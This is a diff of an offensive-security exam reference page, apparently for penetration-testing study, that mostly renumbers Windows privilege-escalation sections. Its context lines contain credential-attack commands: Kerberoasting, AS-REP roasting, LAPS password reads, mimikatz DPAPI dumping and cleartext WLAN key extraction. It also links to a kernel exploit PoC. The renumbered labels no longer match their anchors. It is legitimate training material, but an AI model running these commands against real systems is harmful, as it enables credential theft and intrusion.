@@ -4461,7 +4461,7 @@ windowsExtra:[['Windows post-shell workflow','ref-13-0-v16-windows-post-shell-wo
 {id:'tools',title:'3. Automated pass — SAVE + READ',why:'Use automation for breadth, then READ the saved output and turn only concrete findings into manual hypotheses. Do not rerun it because you forgot the result.',
 linux:'tools',windows:'tools',
 linuxExtra:[['Automated enumeration','ref-12-12-automated-enumeration-run-then-manually-validate']],
-windowsExtra:[['Automated tools (first set)','ref-13-1-automated-tools-run-these-first']]},
+windowsExtra:[['Automated enumeration','ref-13-1-automated-tools-run-these-first']]},
 {id:'credentials',title:'4. Credentials / secrets',why:'History, SSH material, saved credentials, autologon/unattend data and app configs frequently create direct root/SYSTEM access or a stronger identity.',
 linux:'credentials',windows:'credentials',
 linuxExtra:[['SSH, credentials & secrets','ref-12-21-ssh-credentials-secrets']],
@@ -4469,7 +4469,7 @@ windowsExtra:[['DPAPI / credential stores','ref-13-6-dpapi-credential-stores'],[
 {id:'privilege',title:'5. Privilege mechanism — Linux: sudo · Windows: token privileges',why:'Linux: the exact sudo rule. Windows: the exact token privilege and its compatible primitive. A named privilege is only a lead until its primitive is validated.',
 linux:'sudo',windows:'privileges',
 linuxExtra:[['Sudo — configuration, escapes & CVEs','ref-12-13-sudo-configuration-escapes-cves']],
-windowsExtra:[['Token / Potato decision tree','ref-13-4-token-impersonation-potato-decision-tree'],['Potato attacks','ref-13-19-token-impersonation-potato-attacks'],['Sensitive privilege abuse','ref-13-20-sensitive-privilege-abuse'],['SeBackup / SeRestore','ref-13-11-sebackup-serestore-sensitive-file-access']]},
+windowsExtra:[['Token impersonation / Potato attacks','ref-13-4-token-impersonation-potato-decision-tree'],['Potato invocations','ref-13-19-token-impersonation-potato-attacks'],['Sensitive privilege abuse','ref-13-20-sensitive-privilege-abuse'],['SeBackup / SeRestore','ref-13-11-sebackup-serestore-sensitive-file-access']]},
 {id:'services',title:'6. SUID/caps (Linux) · Services (Windows)',why:'Linux: SUID/SGID/capabilities. Windows: services. Both need the same proof: privileged context + a controllable object + a reliable trigger.',
 linux:'suidcaps',windows:'services',
 linuxExtra:[['SUID / SGID binaries','ref-12-14-suid-sgid-binaries'],['Linux capabilities','ref-12-18-linux-capabilities']],
@@ -4485,7 +4485,7 @@ windowsExtra:[['Named pipes / IPC','ref-13-5-named-pipes-ipc']]},
 {id:'writable',title:'9. Writable / registry & config',why:'Do not treat “writable” alone as privesc. Prove a privileged caller, a controllable object and a reliable trigger, then change the smallest possible thing.',
 linux:'writable',windows:'registry',
 linuxExtra:[['Writable files, directories & ownership','ref-12-15-writable-files-directories-ownership'],['PATH hijacking','ref-12-17-path-hijacking'],['Wildcards, symlinks & TOCTOU','ref-12-26-wildcards-symlinks-toctou']],
-windowsExtra:[['Registry / ACL / file permissions','ref-13-10-registry-acl-file-permission-methodology'],['AlwaysInstallElevated / installer policy','ref-13-18-registry-alwaysinstallelevated'],['DLL hijacking','ref-13-21-dll-hijacking']]},
+windowsExtra:[['Registry / ACL / file permissions','ref-13-10-registry-acl-file-permission-methodology'],['AlwaysInstallElevated / installer policy','ref-13-18-registry-alwaysinstallelevated'],['DLL / COM hijacking','ref-13-21-dll-hijacking']]},
 {id:'platform',title:'10. Installed / custom apps & groups',why:'Identify non-default software, custom binaries, groups, containers and mounts, then validate exact version/config/permissions before considering a CVE.',
 linux:'platform',windows:'software',
 linuxExtra:[['NFS / RPC / network filesystems','ref-12-20-nfs-rpc-network-filesystems'],['Containers, Docker, LXC & LXD','ref-12-25-containers-docker-lxc-lxd'],['Snap, AppArmor & security frameworks','ref-12-24-snap-apparmor-security-frameworks'],['Application / language / plugin hijacking','ref-12-27-application-language-plugin-hijacking']],
@@ -8532,7 +8532,7 @@ SOURCE PATH/COMMAND:
 LOCAL OR DOMAIN:
 VALID ON:
 ACCESS GAINED:
-</code></pre><hr/><h2 id="ref-c4-post-shell-single-source">C4. I HAVE A SHELL — WHAT NOW?</h2><p>Use the unified <a href="#ref-post-shell-enumeration">Post-Shell Enumeration — Linux &amp; Windows</a> guide. It contains the detailed commands, checks and branch order for both operating systems.</p><ul><li><a href="#ref-12-11-linux-privesc-situational-awareness-always-start-here">Linux: unified desk step 1 — situational awareness / baseline → enumerate → validate → privilege escalation</a></li><li><a href="#ref-13-0-v16-windows-post-shell-workflow">Windows: unified desk step 1 — post-shell workflow → baseline → enumerate → validate → privilege escalation</a></li></ul><p>For target-specific step tracking, open the unified <strong>PrivEsc — One Place</strong> desk (06-privilege-escalation.html, §12 — the 12-step index; Linux steps 12.x, Windows steps 13.x). The old separate Linux / Windows desks were removed on 6 Dec 2026; the unified desk is the only privesc desk. After gaining a new user, token or privilege level, repeat the relevant post-shell checks.</p><hr/><h2 id="ref-c5-i-have-a-windows-shell-what-now">C5. I HAVE A WINDOWS SHELL — WHAT NOW?</h2><p>Search: <code>[WIN:SHELL]</code></p><p>A Windows shell is not a privilege escalation — it is the start of the Windows post-shell workflow. Follow <a href="#ref-13-0-v16-windows-post-shell-workflow">Windows 13.0 — Windows post-shell workflow</a> in the unified PrivEsc desk (06-privilege-escalation.html, §13.0):</p><pre class="ref-code"><code class="language-text">WINDOWS SHELL
+</code></pre><hr/><h2 id="ref-c4-post-shell-single-source">C4. I HAVE A SHELL — WHAT NOW?</h2><p>Use the unified <a href="#ref-post-shell-enumeration">Post-Shell Enumeration — Linux &amp; Windows</a> guide. It contains the detailed commands, checks and branch order for both operating systems.</p><ul><li><a href="#ref-12-11-linux-privesc-situational-awareness-always-start-here">Linux: unified desk step 1 — situational awareness / baseline → enumerate → validate → privilege escalation</a></li><li><a href="#ref-13-0-v16-windows-post-shell-workflow">Windows: unified desk step 1 — post-shell workflow → baseline → enumerate → validate → privilege escalation</a></li></ul><p>For target-specific step tracking, open the unified <strong>PrivEsc — One Place</strong> desk (06-privilege-escalation.html, §12 — the 12-step index; Linux steps 12.x, Windows steps 13.x). The old separate Linux / Windows desks were removed on 6 Dec 2026; the unified desk is the only privesc desk. After gaining a new user, token or privilege level, repeat the relevant post-shell checks.</p><hr/><h2 id="ref-c5-i-have-a-windows-shell-what-now">C5. I HAVE A WINDOWS SHELL — WHAT NOW?</h2><p>Search: <code>[WIN:SHELL]</code></p><p>A Windows shell is not a privilege escalation — it is the start of the Windows post-shell workflow. Follow <a href="#ref-13-0-v16-windows-post-shell-workflow">Windows 13.1 — Windows post-shell workflow</a> in the unified PrivEsc desk (06-privilege-escalation.html, §13.1):</p><pre class="ref-code"><code class="language-text">WINDOWS SHELL
   ↓
 1. Stabilise — confirm whoami / privileges, get a stable session (prefer Evil-WinRM over a raw reverse shell)
   ↓
@@ -8543,7 +8543,7 @@ ACCESS GAINED:
 4. Validate — every finding needs a concrete check before you act on it
   ↓
 5. Escalate — only the validated path, then re-enumerate at the new privilege level
-</code></pre><p>If the shell is a low-privilege CMD session, do not start running exploits. Run the Windows 13.0 baseline first — most Windows privesc paths are found in enumeration, not in exploit selection.</p><hr/><h2 id="ref-c6-i-have-domain-credentials-what-now">C6. I HAVE DOMAIN CREDENTIALS — WHAT NOW?</h2><p>Search: <code>[AD:FLOW]</code></p><pre class="ref-code"><code class="language-text">DOMAIN CREDS
+</code></pre><p>If the shell is a low-privilege CMD session, do not start running exploits. Run the Windows 13.1 baseline first — most Windows privesc paths are found in enumeration, not in exploit selection.</p><hr/><h2 id="ref-c6-i-have-domain-credentials-what-now">C6. I HAVE DOMAIN CREDENTIALS — WHAT NOW?</h2><p>Search: <code>[AD:FLOW]</code></p><pre class="ref-code"><code class="language-text">DOMAIN CREDS
    ↓
 DC + DNS + DOMAIN + TIME correct?
    ↓
@@ -8842,11 +8842,11 @@ AUTH SUCCESS WITHOUT ADMIN SIGNAL
 [WIN:SERVICE]
 [WIN:TASK]
 [WIN:SEIMPERSONATE]
-[WIN:PIPE]   # 06 §13.5
+[WIN:PIPE]   # 06 §13.13
 [WIN:DPAPI]
 [WIN:PRIV]
-[WIN:LAPS]   # 06 §13.8
-[WIN:DLL]   # 06 §13.9
+[WIN:LAPS]   # 06 §13.9
+[WIN:DLL]   # 06 §13.10
 [WIN:REGISTRY]
 [WIN:BACKUP]
 [WIN:KERNEL]
@@ -12636,7 +12636,7 @@ Current user
 Current user
   └─ GenericWrite over USER_A
        └─ inspect whether a specific writable attribute enables a valid next step
-</code></pre><h3>Evidence checklist</h3><ul><li>[ ] Exact current principal and its effective nested group memberships</li><li>[ ] Exact BloodHound edge(s), direction and target object</li><li>[ ] Whether the permission is inherited or directly assigned</li><li>[ ] Required protocol, authentication context and target reachability</li><li>[ ] Existing ACL/value backed up before a mutation</li><li>[ ] Resulting identity/permission independently verified</li><li>[ ] Temporary changes restored and graph re-collected</li></ul><div class="ref-note"><strong>DCSync gate:</strong> membership in a group with a promising name is not proof of replication rights. Verify the effective <code>DS-Replication-Get-Changes</code> and <code>DS-Replication-Get-Changes-All</code> rights on the domain naming context before considering a targeted DCSync operation. Do not grant or exercise replication rights unless the exact path and current exam rules justify it.</div></details><details id="ref-9-6a-v16-impacket-013-ad-helpers"><summary>⚙ 9.6A Impacket 0.13 AD Helpers — ACL, Owner, LAPS, Computers, dMSA</summary><p><span class="v16-ref-tier v16-ref-core">✓ CORE</span> Impacket 0.13.1 added/strengthened helpers that map directly to common BloodHound findings. Use your installed <code>-h</code> output as the syntax authority.</p><h3>WriteDACL / DACL inspection</h3><pre class="ref-code"><code class="language-bash"># Read exact target DACL first
+</code></pre><h3>Evidence checklist</h3><ul><li>[ ] Exact current principal and its effective nested group memberships</li><li>[ ] Exact BloodHound edge(s), direction and target object</li><li>[ ] Whether the permission is inherited or directly assigned</li><li>[ ] Required protocol, authentication context and target reachability</li><li>[ ] Existing ACL/value backed up before a mutation</li><li>[ ] Resulting identity/permission independently verified</li><li>[ ] Temporary changes restored and graph re-collected</li></ul><div class="ref-note"><strong>DCSync gate:</strong> membership in a group with a promising name is not proof of replication rights. Verify the effective <code>DS-Replication-Get-Changes</code> and <code>DS-Replication-Get-Changes-All</code> rights on the domain naming context before considering a targeted DCSync operation. Do not grant or exercise replication rights unless the exact path and current exam rules justify it.</div></details><details id="ref-9-6a-v16-impacket-013-ad-helpers"><summary>⚙ 9.6A Impacket 0.13 AD Helpers — ACL, Owner, LAPS, Computers, dMSA</summary><p><span class="v16-ref-tier v16-ref-core">✓ CORE</span> Impacket 0.13.2 added/strengthened helpers that map directly to common BloodHound findings. Use your installed <code>-h</code> output as the syntax authority.</p><h3>WriteDACL / DACL inspection</h3><pre class="ref-code"><code class="language-bash"># Read exact target DACL first
 impacket-dacledit -action read -target 'TARGET' -dc-ip $DC_IP "$DOMAIN/$AUTH_USER"  # password prompt
 
 # Back up before state-changing abuse
@@ -12665,7 +12665,7 @@ impacket-GetLAPSPassword "$DOMAIN/$AUTH_USER" -dc-ip $DC_IP -computer 'HOSTNAME$
 # Start with the SEARCH action to identify OUs where the current principal has the required permissions:
 # List OUs first, then scope SEARCH to the one OU where you have rights:
 #   impacket-badsuccessor -action SEARCH -dc-ip $DC_IP "$DOMAIN/$AUTH_USER"  # add the OU scope from the listing; confirm the action name/syntax with installed -h first
-# Only consider add/modify/delete after you can state the exact permission, target OU, resulting identity and rollback.</code></pre><p><strong>BloodHound translation:</strong> edge → exact object → exact ACE/attribute → read/backup → minimum change → validate resulting access → preserve rollback.</p><h3>0.13.1 exam-relevant changes</h3><ul><li><strong>AES-first Kerberoasting:</strong> <code>GetUserSPNs.py</code> now exposes <code>-no-rc4</code>. Use it only when the ordinary request fails because RC4 is disabled; the installed <code>-h</code> remains authoritative.</li><li><strong>SMB client:</strong> current <code>impacket-smbclient</code> improves listings, DFS handling and recursive <code>rget</code>. List first and download only files necessary for the objective.</li><li><strong>Directory operations:</strong> 0.13.1 includes ACL/owner lookup fixes, updated key-credential handling for current Windows behavior and fixes for BadSuccessor false negatives.</li><li><strong>DPAPI/SCCM:</strong> new <code>impacket-dpapidump</code> is a privileged, late-stage remote collection option—not initial enumeration.</li></ul><pre class="ref-code"><code class="language-bash"># Ordinary request first; AES/no-RC4 fallback only when the environment requires it
+# Only consider add/modify/delete after you can state the exact permission, target OU, resulting identity and rollback.</code></pre><p><strong>BloodHound translation:</strong> edge → exact object → exact ACE/attribute → read/backup → minimum change → validate resulting access → preserve rollback.</p><h3>0.13.2 exam-relevant changes</h3><ul><li><strong>AES-first Kerberoasting:</strong> <code>GetUserSPNs.py</code> now exposes <code>-no-rc4</code>. Use it only when the ordinary request fails because RC4 is disabled; the installed <code>-h</code> remains authoritative.</li><li><strong>SMB client:</strong> current <code>impacket-smbclient</code> improves listings, DFS handling and recursive <code>rget</code>. List first and download only files necessary for the objective.</li><li><strong>Directory operations:</strong> 0.13.2 includes ACL/owner lookup fixes, updated key-credential handling for current Windows behavior and fixes for BadSuccessor false negatives.</li><li><strong>DPAPI/SCCM:</strong> new <code>impacket-dpapidump</code> is a privileged, late-stage remote collection option—not initial enumeration.</li></ul><pre class="ref-code"><code class="language-bash"># Ordinary request first; AES/no-RC4 fallback only when the environment requires it
 impacket-GetUserSPNs "$DOMAIN/$USER" -dc-ip "$DC_IP" -request -outputfile kerberoast.txt  # password prompt
 impacket-GetUserSPNs "$DOMAIN/$USER" -dc-ip "$DC_IP" -request -no-rc4 -outputfile kerberoast-aes.txt  # password prompt
 
@@ -12952,7 +12952,7 @@ FOOTHOLD
 2. Obvious writable/upload/file-read/command primitives
 3. Known exact-version exploit with matching prerequisites
 4. Complex or unstable exploit chain
-</code></pre><h3>First 5 minutes after a Linux shell</h3><p>See 12.11 (Linux situational awareness — ALWAYS START HERE) — the <code>id</code> / <code>sudo -l</code> / SUID / capability checks live there and are not repeated here, so the two copies cannot drift apart. Then immediately start <code>pspy</code>/LinPEAS in parallel while manually checking cron/systemd, credentials, writable services/scripts and internal listeners.</p><h3>First 5 minutes after a Windows shell</h3><p>See 13.0 (Windows post-shell workflow) and 13.1 — the <code>whoami /all</code> / <code>whoami /priv</code> / <code>schtasks</code> / <code>sc query</code> checks live there and are not repeated here.</p><p>For PrivescCheck, run the report command below, then run WinPEAS/Seatbelt as appropriate and <strong>read the output carefully</strong>.</p><pre class="ref-code"><code class="language-powershell">powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "& { . .\PrivescCheck.ps1; Invoke-PrivescCheck -Report TXT,HTML }"</code></pre><p>Recent 2026 pass feedback repeatedly highlights lost time caused by running tools but overlooking their results.</p><h3>"Kitchen sink" does NOT mean random</h3><p>Automated enumeration is useful only after you have a baseline. Keep a short shortlist:</p><pre class="ref-code"><code class="language-text">HIGH CONFIDENCE / MEDIUM CONFIDENCE
+</code></pre><h3>First 5 minutes after a Linux shell</h3><p>See 12.11 (Linux situational awareness — ALWAYS START HERE) — the <code>id</code> / <code>sudo -l</code> / SUID / capability checks live there and are not repeated here, so the two copies cannot drift apart. Then immediately start <code>pspy</code>/LinPEAS in parallel while manually checking cron/systemd, credentials, writable services/scripts and internal listeners.</p><h3>First 5 minutes after a Windows shell</h3><p>See 13.1 (Windows post-shell workflow) and 13.2 — the <code>whoami /all</code> / <code>whoami /priv</code> / <code>schtasks</code> / <code>sc query</code> checks live there and are not repeated here.</p><p>For PrivescCheck, run the report command below, then run WinPEAS/Seatbelt as appropriate and <strong>read the output carefully</strong>.</p><pre class="ref-code"><code class="language-powershell">powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "& { . .\PrivescCheck.ps1; Invoke-PrivescCheck -Report TXT,HTML }"</code></pre><p>Recent 2026 pass feedback repeatedly highlights lost time caused by running tools but overlooking their results.</p><h3>"Kitchen sink" does NOT mean random</h3><p>Automated enumeration is useful only after you have a baseline. Keep a short shortlist:</p><pre class="ref-code"><code class="language-text">HIGH CONFIDENCE / MEDIUM CONFIDENCE
 LOW CONFIDENCE / PARKED
 </code></pre><p>Work high-confidence paths first.</p></details><h2 id="ref-ad-cheat-sheet">AD CHEAT SHEET — CONDENSED (INLINED IN THE SINGLE FILE)</h2><blockquote><p><strong>What this is:</strong> the condensed AD reference that ships inside <code>index.html</code>. It covers the 12 winning steps, the 14 BloodHound edge plans, Kerberoast/AS-REP, the credential routes, the 8 Rubeus routes, LAPS/gMSA/DCSync and rollback — in short form, with the exact commands from the AD hub and edge planner.</p><p><strong>Also in the single file:</strong> the two full AD reference pages — BloodHound ACL abuse, all edges (<code>src/content/30-active-directory/bloodhound-acl-abuse-all-edges.html</code>, 538,761 bytes) and AD commands quick reference (<code>src/content/30-active-directory/ad-commands-quick-reference.html</code>, 137,545 bytes) — are inlined into <code>index.html</code> (6 Dec 2026), so a lone <code>index.html</code> download contains them with no extra folder. Their detail (per-edge prereq/read/action/verify/rollback text, full command builders) lives there and in <code>04-active-directory.html</code>. If this sheet and a full page disagree, the full page wins.</p></blockquote><details id="ref-ad-cheat-winning-line" open><summary>AD winning line — 12 steps</summary><ol><li><b>Context:</b> DC / DNS / time / scope baseline. Kerberos errors are meaningless until these are right.</li><li><b>Authenticate:</b> prove the starting identity (issued password, hash, ticket, anonymous) — once, do not spray.</li><li><b>Visibility:</b> shares, users, groups, reachable member hosts. Authenticated [+] is not admin.</li><li><b>Kerberos:</b> targeted Kerberoast / AS-REP only for discovered candidates. PREAUTH_REQUIRED is not roastable.</li><li><b>Graph:</b> BloodHound collect under your real identity; start at your controlled principal, validate each outgoing edge manually.</li><li><b>AD CS:</b> only when a CA/template exists. An ESC label is a hypothesis until CA, template and enrollment rights are proven.</li><li><b>Control:</b> prove actual ACL/group/object control — source principal, target object, exact right, reversible plan.</li><li><b>Material:</b> credential material → one justified protocol. Password, hash, ccache, certificate and key are not interchangeable.</li><li><b>Edge:</b> execute ONE validated edge; save pre-state, prove the result, roll back.</li><li><b>Member:</b> prove one member-host shell or admin access. An SMB bind is not a shell.</li><li><b>Pivot:</b> new identity/shell → local privesc → re-collect the graph.</li><li><b>Finish:</b> domain objective → bank proof → record reproduction.</li></ol></details><details id="ref-ad-cheat-edges"><summary>BloodHound edge plans — 14, one validated edge at a time</summary><table><thead><tr><th>Edge</th><th>Target</th><th>Risk</th><th>Rule</th></tr></thead><tbody><tr><td>GenericAll / GenericWrite → user</td><td>User</td><td>medium</td><td>Least disruptive reversible branch whose prerequisites you can prove.</td></tr><tr><td>WriteSPN → user</td><td>User</td><td>medium</td><td>Add one SPN, request one TGS, remove the exact SPN. Crack offline.</td></tr><tr><td>AddMember → group</td><td>Group</td><td>medium</td><td>Add only the controlled principal, prove access, remove that one membership.</td></tr><tr><td>ForceChangePassword → user</td><td>User</td><td><b>high — NO SAFE GENERIC ROLLBACK</b></td><td>Only when no safer branch exists and the identity is necessary. Old password unknown = cannot restore.</td></tr><tr><td>WriteDacl → object</td><td>Any object</td><td>high</td><td>Back up the full DACL first; grant one minimum right; restore the saved descriptor.</td></tr><tr><td>WriteOwner → object</td><td>Any object</td><td>high</td><td>Record the original owner first. Ownership alone grants nothing downstream.</td></tr><tr><td>AddKeyCredentialLink (Shadow Creds)</td><td>User/computer</td><td>medium</td><td>Exact-device workflow only; save pre-state with <code>certipy shadow list</code> first. Never clear all keys.</td></tr><tr><td>AllowedToAct / RBCD → computer</td><td>Computer</td><td>high</td><td>Needs a controlled service account with an SPN. Never use flush.</td></tr><tr><td>AdminTo → computer</td><td>Computer</td><td>low</td><td>Proves local admin in the graph; execution still needs reachability and a working token.</td></tr><tr><td>CanPSRemote → computer</td><td>Computer</td><td>low</td><td>Needs TCP 5985/5986. Does not guarantee an elevated token.</td></tr><tr><td>CanRDP → computer</td><td>Computer</td><td>low</td><td>Needs TCP 3389; NLA and policy can still block the session.</td></tr><tr><td>ReadLAPSPassword → computer</td><td>Computer</td><td>medium</td><td>Local credential only — map it to the exact computer object/host.</td></tr><tr><td>ReadGMSAPassword → gMSA</td><td>gMSA</td><td>medium</td><td>Confirm the exact gMSA and one host/service relationship that makes it useful.</td></tr><tr><td>DCSync → domain</td><td>Domain</td><td>medium</td><td>Needs GetChanges + GetChangesAll. Dump one required account first (<code>-just-dc-user</code>), never the whole domain first.</td></tr></tbody></table><p>Full per-plan prereq / read / action / verify / rollback text: the BloodHound edge planner in the AD detailed desk (AD hub steps 7 and 9 link to it) and the BloodHound ACL reference page.</p></details><details id="ref-ad-cheat-kerberos"><summary>Kerberoast / AS-REP</summary><pre>impacket-GetNPUsers $DOMAIN/ -usersfile loot/valid-users.txt -no-pass -request -outputfile asrep_hashes.txt
 Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt
@@ -13173,7 +13173,7 @@ sekurlsa::dpapi
 # ── WIRELESS PASSWORDS ──
 netsh wlan show profiles
 netsh wlan show profile name="&lt;profile-from-the-list-above&gt;" key=clear    # cleartext key! — SSID is not a profile name
-</code></pre></details><hr/><span id="ref-c4-i-have-a-linux-shell-what-now"></span><h2 id="ref-12-privilege-escalation-linux-every-vector">12. PRIVILEGE ESCALATION --- LINUX (EVERY VECTOR)</h2><div class="privescUnifiedIndex"><!-- #847: index mirrors privesc-unified.js MAP; update together. --><p><b>Privilege Escalation — One Place: unified index.</b> Linux (12.x) and Windows (13.x) use the same 12 steps in the same order in the unified desk. Pick your step, then your OS. The detailed sections below are unchanged. Windows-only checks (Potato/token, DPAPI, named pipes, LAPS, DLL hijack, SeBackup) and Linux-only checks (sudo, SUID/caps, cron/systemd, containers, NFS) are linked inside each step of the unified desk.</p><table><tr><th>Step</th><th>Linux (12.x)</th><th>Windows (13.x)</th></tr><tr><td>1. Baseline</td><td><button type="button" onclick="openRef('ref-12-11-linux-privesc-situational-awareness-always-start-here')">12.11 Situational awareness — start here →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">13.0 Windows post-shell workflow →</button></td></tr><tr><td>2. Filesystem / software triage</td><td><button type="button" onclick="openRef('ref-12-31-linux-practical-attack-trees-finding-validation-path')">12.31 Linux attack trees →</button></td><td><button type="button" onclick="openRef('ref-13-0-filesystem-triage')">13.0 Fast filesystem triage →</button></td></tr><tr><td>3. Automated pass — SAVE + READ</td><td><button type="button" onclick="openRef('ref-12-12-automated-enumeration-run-then-manually-validate')">12.12 Automated enumeration →</button></td><td><button type="button" onclick="openRef('ref-13-1-automated-tools-run-these-first')">13.1 Automated tools — run these first →</button></td></tr><tr><td>4. Credentials / secrets</td><td><button type="button" onclick="openRef('ref-12-21-ssh-credentials-secrets')">12.21 SSH, credentials &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-6-dpapi-credential-stores')">13.6 DPAPI / credential stores →</button></td></tr><tr><td>5. Privilege mechanism</td><td><button type="button" onclick="openRef('ref-12-13-sudo-configuration-escapes-cves')">12.13 Sudo — configuration, escapes &amp; CVEs →</button></td><td><button type="button" onclick="openRef('ref-13-4-token-impersonation-potato-decision-tree')">13.4 Token / Potato decision tree →</button></td></tr><tr><td>6. SUID / services &amp; permissions</td><td><button type="button" onclick="openRef('ref-12-14-suid-sgid-binaries')">12.14 SUID / SGID binaries →</button></td><td><button type="button" onclick="openRef('ref-13-2-services-acl-binary-registry-path')">13.2 Services — ACL + binary + registry + path →</button></td></tr><tr><td>7. Scheduled execution</td><td><button type="button" onclick="openRef('ref-12-16-cron-timers-scheduled-jobs')">12.16 Cron, timers &amp; scheduled jobs →</button></td><td><button type="button" onclick="openRef('ref-13-3-scheduled-tasks-autoruns')">13.3 Scheduled tasks &amp; autoruns →</button></td></tr><tr><td>8. Processes / listeners</td><td><button type="button" onclick="openRef('ref-12-22-processes-proc-ipc-secrets-in-memory')">12.22 Processes, /proc, IPC &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-5-named-pipes-ipc')">13.5 Named pipes / IPC →</button></td></tr><tr><td>9. Writable / registry &amp; config</td><td><button type="button" onclick="openRef('ref-12-15-writable-files-directories-ownership')">12.15 Writable files &amp; ownership →</button></td><td><button type="button" onclick="openRef('ref-13-10-registry-acl-file-permission-methodology')">13.10 Registry / ACL / file permissions →</button></td></tr><tr><td>10. Installed / custom apps &amp; groups</td><td><button type="button" onclick="openRef('ref-12-20-nfs-rpc-network-filesystems')">12.20 NFS →</button> <button type="button" onclick="openRef('ref-12-25-containers-docker-lxc-lxd')">12.25 Containers →</button> <button type="button" onclick="openRef('ref-12-24-snap-apparmor-security-frameworks')">12.24 Snap →</button> <button type="button" onclick="openRef('ref-12-27-application-language-plugin-hijacking')">12.27 App hijack →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">13.0 Installed / custom applications →</button></td></tr><tr><td>11. Re-enumerate after context change</td><td><button type="button" onclick="openRef('ref-10-2-linux-internal-enumeration-advanced')">10.2 Linux internal enumeration — advanced →</button></td><td><button type="button" onclick="openRef('ref-13-14-windows-privesc-decision-tree')">13.14 Windows privesc decision tree →</button></td></tr><tr><td>12. Kernel / driver / CVE LAST</td><td><button type="button" onclick="openRef('ref-12-28-kernel-driver-package-cve-triage')">12.28 Kernel / driver / package CVE triage →</button></td><td><button type="button" onclick="openRef('ref-13-12-kernel-driver-cve-triage')">13.12 Kernel / driver CVE triage →</button></td></tr></table></div><details id="ref-12-1-copy-fail-cve-2026-31431"><summary>⚠ 12.1 Copy Fail --- CVE-2026-31431</summary><ul><li>Theori PoC: <a data-pre-exam-only href="https://github.com/theori-io/copy-fail-CVE-2026-31431" target="_blank" rel="noopener noreferrer">https://github.com/theori-io/copy-fail-CVE-2026-31431 ↗</a></li><li>Alternate Python PoC: <a data-pre-exam-only href="https://github.com/danielino/copy-fail-CVE-2026-31431/blob/main/copy_fail_exp.py" target="_blank" rel="noopener noreferrer">https://github.com/danielino/copy-fail-CVE-2026-31431/blob/main/copy_fail_exp.py ↗</a></li></ul><p>Linux kernel local privilege escalation research/PoCs. Verify the exact kernel/distro build and prerequisites.</p><p><b>UNVERIFIED / triage only — verify before use.</b> Affected (per the PoC repos): kernels from 4.14; fixed in 5.10.254 / 5.15.204 / 6.1.170 / 6.6.137 / 6.12.85 — confirm the exact fixed kernel for the target distro against NVD before use. Check first: <code>uname -r; lsmod | grep algif_aead</code> (the <code>AF_ALG</code>/<code>algif_aead</code> path is a prerequisite). The <code>danielino</code> fork is unverified vs the Theori PoC — treat it as unverified.</p><pre class="ref-code"><code class="language-bash"># No verified runnable invocation is recorded in this file — do not start here
+</code></pre></details><hr/><span id="ref-c4-i-have-a-linux-shell-what-now"></span><h2 id="ref-12-privilege-escalation-linux-every-vector">12. PRIVILEGE ESCALATION --- LINUX (EVERY VECTOR)</h2><div class="privescUnifiedIndex"><!-- #847: index mirrors privesc-unified.js MAP; update together. --><p><b>Privilege Escalation — One Place: unified index.</b> Linux (12.x) and Windows (13.x) use the same 12 steps in the same order in the unified desk. Pick your step, then your OS. The detailed sections below follow the same vector order. Windows-only checks (Potato/token, DPAPI, named pipes, LAPS, DLL hijack, SeBackup) and Linux-only checks (sudo, SUID/caps, cron/systemd, containers, NFS) are linked inside each step of the unified desk.</p><table><tr><th>Step</th><th>Linux (12.x)</th><th>Windows (13.x)</th></tr><tr><td>1. Baseline</td><td><button type="button" onclick="openRef('ref-12-11-linux-privesc-situational-awareness-always-start-here')">12.11 Situational awareness — start here →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">13.1 Windows post-shell workflow →</button></td></tr><tr><td>2. Filesystem / software triage</td><td><button type="button" onclick="openRef('ref-12-31-linux-practical-attack-trees-finding-validation-path')">12.31 Linux attack trees →</button></td><td><button type="button" onclick="openRef('ref-13-0-filesystem-triage')">13.1 Fast filesystem triage →</button></td></tr><tr><td>3. Automated pass — SAVE + READ</td><td><button type="button" onclick="openRef('ref-12-12-automated-enumeration-run-then-manually-validate')">12.12 Automated enumeration →</button></td><td><button type="button" onclick="openRef('ref-13-1-automated-tools-run-these-first')">13.2 Automated tools — run these first →</button></td></tr><tr><td>4. Credentials / secrets</td><td><button type="button" onclick="openRef('ref-12-21-ssh-credentials-secrets')">12.21 SSH, credentials &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-6-dpapi-credential-stores')">13.8 DPAPI / credential stores →</button></td></tr><tr><td>5. Privilege mechanism</td><td><button type="button" onclick="openRef('ref-12-13-sudo-configuration-escapes-cves')">12.13 Sudo — configuration, escapes &amp; CVEs →</button></td><td><button type="button" onclick="openRef('ref-13-4-token-impersonation-potato-decision-tree')">13.6 Token / Potato decision tree →</button></td></tr><tr><td>6. SUID / services &amp; permissions</td><td><button type="button" onclick="openRef('ref-12-14-suid-sgid-binaries')">12.14 SUID / SGID binaries →</button></td><td><button type="button" onclick="openRef('ref-13-2-services-acl-binary-registry-path')">13.3 Services — ACL + binary + registry + path →</button></td></tr><tr><td>7. Scheduled execution</td><td><button type="button" onclick="openRef('ref-12-16-cron-timers-scheduled-jobs')">12.16 Cron, timers &amp; scheduled jobs →</button></td><td><button type="button" onclick="openRef('ref-13-3-scheduled-tasks-autoruns')">13.4 Scheduled tasks &amp; autoruns →</button></td></tr><tr><td>8. Processes / listeners</td><td><button type="button" onclick="openRef('ref-12-22-processes-proc-ipc-secrets-in-memory')">12.22 Processes, /proc, IPC &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-5-named-pipes-ipc')">13.13 Named pipes / IPC →</button></td></tr><tr><td>9. Writable / registry &amp; config</td><td><button type="button" onclick="openRef('ref-12-15-writable-files-directories-ownership')">12.15 Writable files &amp; ownership →</button></td><td><button type="button" onclick="openRef('ref-13-10-registry-acl-file-permission-methodology')">13.11 Registry / ACL / file permissions →</button></td></tr><tr><td>10. Installed / custom apps &amp; groups</td><td><button type="button" onclick="openRef('ref-12-20-nfs-rpc-network-filesystems')">12.20 NFS →</button> <button type="button" onclick="openRef('ref-12-25-containers-docker-lxc-lxd')">12.25 Containers →</button> <button type="button" onclick="openRef('ref-12-24-snap-apparmor-security-frameworks')">12.24 